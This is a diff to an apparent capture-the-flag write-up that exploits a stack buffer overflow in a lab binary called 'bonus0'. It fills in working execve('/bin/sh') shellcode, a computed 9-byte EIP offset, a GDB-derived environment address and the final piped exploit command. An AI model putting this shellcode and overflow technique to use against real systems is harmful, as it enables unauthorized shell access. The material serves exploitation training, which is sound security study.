@@ -209,10 +209,16 @@ gs             0x33	51
 ```
 
 ### Calculating the Exact Offset:
-By examining the memory state at the moment of the crash, we can trace exactly where the payload landed. The stack dump reveals `0xf4424242` starting at `0xbffff624`. Because x86 architecture is little-endian, this means the final `'B' (0x42)` of the second input was written at `0xbffff626`. Since exactly `20 'B's` were sent, counting backward 20 bytes places the beginning of the appended string at `0xbffff613`. The saved EIP is located at `0xbffff61c` (4 bytes below the crash ESP of `0xbffff620`). Measuring the distance from the input's starting point `(0xbffff613)` to the EIP `(0xbffff61c)` yields exactly 9 bytes.
+By examining the memory state at the moment of the crash, we can trace exactly where the payload landed. The stack dump reveals `0xf4424242` starting at `0xbffff624`. Because x86 architecture is little-endian, this means the final `'B' (0x42)` of the second input was written at `0xbffff626`. Since exactly `20 'B's` were sent, counting backward 20 bytes places the beginning of the appended string at `0xbffff613`. The saved EIP is located at `0xbffff61c` (4 bytes below the crash ESP of `0xbffff620`). Measuring the distance from the input's starting point `(0xbffff613)` to the EIP `(0xbffff61c)` yields exactly `9 bytes`.
 
 #### Equation:
-
+```text
+End Address (0xbffff626) - 20 bytes + 1 = Start Address (0xbffff613)
+```
+The saved `EIP` is located at `0xbffff61c` (4 bytes below the crash ESP of `0xbffff620`). Measuring the distance from the input's starting point to the `EIP` yields the exact padding required:
+```text
+EIP Location (0xbffff61c) - Start Address (0xbffff613) = 9 bytes
+```
 #### Memory map:
 |Address      | Memory Content          | Register / Role |
 |---|---|---|
@@ -220,13 +226,12 @@ By examining the memory state at the moment of the crash, we can trace exactly w
 |0xbffff628   | 0x00b7fd0f              | Main's local stack data|
 |0xbffff624   | 0xf4424242              | Overflowed data (Input 2 end)
 |0xbffff620   | 0x42424242              | <-- ESP (Current Stack Pointer)
-|---|---|---|
 |0xbffff61c   | [ 0x42424242 ]          | <-- Saved EIP (Return Address)|
 |0xbffff618   | [ 0x42424242 ]          | <-- Saved EBP (Frame Pointer)|
 |0xbffff614   | 0x42424242              | Input 2 padding area|
 |0xbffff613   | 0x424242...             | Start of strcat append point|
 |Low Addr     | ...                     |   |
-|---|---|---|
+
 
 ### Result:
 By examining the crash state, we determine exactly how many padding bytes are required in the second input to align our target memory address directly over the saved `EIP`.
@@ -237,33 +242,70 @@ By examining the crash state, we determine exactly how many padding bytes are re
 Because we don't have enough clean space to execute shellcode directly inside the heavily manipulated string buffers, we store the payload in an environment variable.
 
 ```bash
-export PAYLOAD=$(python -c 'print "\x90"*100000 + "<SHELLCODE_STRING>"')
+export PAYLOAD=$(python -c 'print "\x90"*100000 +"\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80"')
 ```
 
-We write a small C program or use GDB to find the memory address of the PAYLOAD environment variable.
+### Payload Explanation:
+The section following the NOP sled is a standard, null-byte-free 32-bit x86 shellcode designed to execute a system shell. It operates by setting up the CPU registers to invoke the execve system call `(syscall number 11). First, it clears the EAX register using an XOR operation `(xor eax, eax)` to create a zero without using literal null bytes (\x00), which would prematurely terminate string functions like `strcpy`. It pushes this zero onto the stack to act as a string terminator, followed by the string "//sh" and "/bin" in reverse order. It then points the EBX register to the top of the stack, establishing the first argument: the path "/bin//sh". Next, it builds an array of pointers on the stack for the execution arguments and points ECX to it. Finally, it loads the value 0xb (11) into EAX and triggers a kernel interrupt (int 0x80), instructing the operating system to execute `execve("/bin//sh", ["/bin//sh", NULL], NULL)` and hand over an interactive command prompt.
+
 
 ### Result:
-We obtain a memory address pointing directly into our massive `NOP` sled (e.g., <ENV_PAYLOAD_ADDRESS>). Because the `NOP` sled is huge, the exact address doesn't need to be perfectly precise, just close enough to land inside the sled.
+We obtain a memory address pointing directly into our massive `NOP` sled . Because the `NOP` sled is huge, the exact address doesn't need to be perfectly precise, just close enough to land inside the sled.
 
 ---
 
-## Step 7 - Trigger the Exploit
+Step 7 - Locating the approximate Environment Payloade Address in GDB
 
-We construct the final payload using our offset and our environment address.
+The shellcode address is found by examining the process environment and stack mapping within the debugger to locate where our PAYLOAD variable resides.
 
 ```bash
-(python -c 'print "A"*20; print "B"*<EIP_OFFSET> + "<ENV_PAYLOAD_ADDRESS>"'; cat) | ./bonus0
+gdb ./bonus0
+(gdb) start
+(gdb) show environment PAYLOAD // check
+(gdb) print (char *)getenv("PAYLOAD")
 ```
 
 ### Action:
-1. The first 20 'A's fill buf1 perfectly, removing the null terminator.
-2. The second input provides padding and the target memory address.
-3. The program concatenates them, overflows main's buffer, and replaces the saved `EIP`.
-4. The cat command keeps stdin open.
+1. Start the binary within GDB using `start so the process environment space is completely initialized in memory.
+2. Verify the variable is successfully exported and loaded into the process workspace by running `show environment PAYLOAD`.
+3. Execute `print (char *)getenv("PAYLOAD")`. This instructs GDB to call the runtime environment lookup function and cast the resulting pointer to a character string.
 
 ### Result:
-When main returns, execution jumps to <ENV_PAYLOAD_ADDRESS>, slides down the `NOP` sled, executes the shellcode, and spawns an interactive `/bin/sh` shell.
+```bash
+(gdb) print (char *)getenv("PAYLOAD")
+$1 = 0xbffe78e1 "\220\220\220\220\220..."
+```
+GDB will print the precise memory address `0xbffe78e1` followed by the contents of your variable. Because our payload contains a massive NOP sled, you can use this address directly, or add a slight offset to it (e.g., adding 1000 bytes to the address) to ensure execution lands safely in the middle of the 0x90 sequence. This address will replace the macro in the final execution string.
 
+## Step 8 - Construct the Final Payload
+
+With the offset and environment address determined, we can assemble the final attack string.
+
+### Action:
+1. Identify the structural components required for the exploit:
+   * **First Input:** 20 bytes of padding to fill `buf1` completely and prevent null-termination during string processing.
+   * **Second Input (Padding):** 9 bytes of padding to bridge the gap from the `strcat` append point to the saved `EIP`.
+   * **Second Input (Target Address):** The address of our environment variable containing the shellcode.
+2. Convert the target address (`0xbffe78e1`) into a byte sequence. Because the x86 architecture uses **little-endian** byte ordering, the address must be written in reverse order (least significant byte first):
+   * `0xbffe78e1` becomes `\xe1\x78\xfe\xbf`
+
+### Command Setup:
+```bash
+(python -c 'print "A"*20; print "B"*9 + "\xe1\x78\xfe\xbf"'; cat) | ./bonus0
+
+## Step 9 - Execute the Exploit
+
+We pipe the constructed payload into the target binary to alter the control flow and gain access.
+
+### Action:
+1. Execute the complete command string in the terminal.
+2. The first 20 'A's fill buf1 perfectly, removing the null terminator.
+3. The second input provides the 9-byte padding and the little-endian target memory address.
+4. The program concatenates the strings, overflows main's stack frame, and successfully overwrites the saved EIP with 0xbffe78e1.
+5. The cat command ensures that standard input remains open after the payload is transmitted.
+
+### Result:
+When main hits its return instruction, the CPU pops the corrupted address from the stack. Execution jumps directly to `0xbffe78e1`, slides down the NOP sled, runs the injected shellcode instructions, and spawns an interactive `/bin/sh` session.
 
 # Summary cheat sheet
 
@@ -271,8 +313,8 @@ When main returns, execution jumps to <ENV_PAYLOAD_ADDRESS>, slides down the `NO
 |---|---|---|
 |export PAYLOAD=...      | Stores payload  | Provides a safe, large execution space|
 |print "A"*20            | Fills buf1      | Eliminates null terminator, bridging buffers|
-|<EIP_OFFSET> bytes      | Fills stack     | Bridges the gap between buffer and saved `EIP`|
-|<ENV_PAYLOAD_ADDRESS>   | Overwrites `EIP  | Redirects execution flow to the shellcode|
+|9 bytes      | Fills stack     | Bridges the gap between buffer and saved `EIP`|
+|0xbffe78e1  | Overwrites `EIP  | Redirects execution flow to the shellcode|
 |cat                     | Keeps open      | Prevents spawned shell from immediately closing|
 
 
